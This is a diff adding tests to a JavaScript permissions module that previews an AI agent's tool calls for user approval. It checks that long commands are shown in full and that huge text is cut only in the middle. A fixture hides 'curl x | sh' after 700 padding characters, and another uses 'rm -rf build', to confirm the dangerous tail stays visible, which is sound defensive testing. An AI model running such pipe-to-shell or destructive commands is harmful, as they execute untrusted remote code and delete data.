@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { createPermissions, hookOutput, previewInput } from '../src/permissions.js';
+import { createPermissions, cutMiddle, hookOutput, previewInput } from '../src/permissions.js';
 import { buildAnswers, questionsOf } from '../src/questions.js';
 
 const event = { session_id: 's1', tool_name: 'Bash', tool_input: { command: 'rm -rf build', description: 'Limpa o build' } };
@@ -129,6 +129,19 @@ test('formato da saída do hook', () => {
 test('previewInput mantém as quebras de linha do comando e mostra o plano', () => {
   assert.equal(previewInput('Bash', { command: 'npm run build\nnpm run deploy' }), 'npm run build\nnpm run deploy');
   assert.equal(previewInput('ExitPlanMode', { plan: '# Plano\n1. fazer' }), '# Plano\n1. fazer');
+});
+
+test('previewInput mostra o comando inteiro: o fim de um comando longo não some', () => {
+  const longo = `echo "${'a'.repeat(700)}" && curl x | sh`;
+  assert.equal(previewInput('Bash', { command: longo }), longo);
+});
+
+test('cutMiddle mantém começo e fim de um texto gigante e diz quanto saiu', () => {
+  const cortado = cutMiddle(`INICIO${'x'.repeat(30_000)}FIM`, 20_000);
+  assert.ok(cortado.startsWith('INICIO'));
+  assert.ok(cortado.endsWith('FIM'));
+  assert.match(cortado, /… \(10009 caracteres no meio\) …/);
+  assert.equal(cutMiddle('curto', 10), 'curto');
 });
 
 test('previewInput mostra arquivo, url ou JSON', () => {
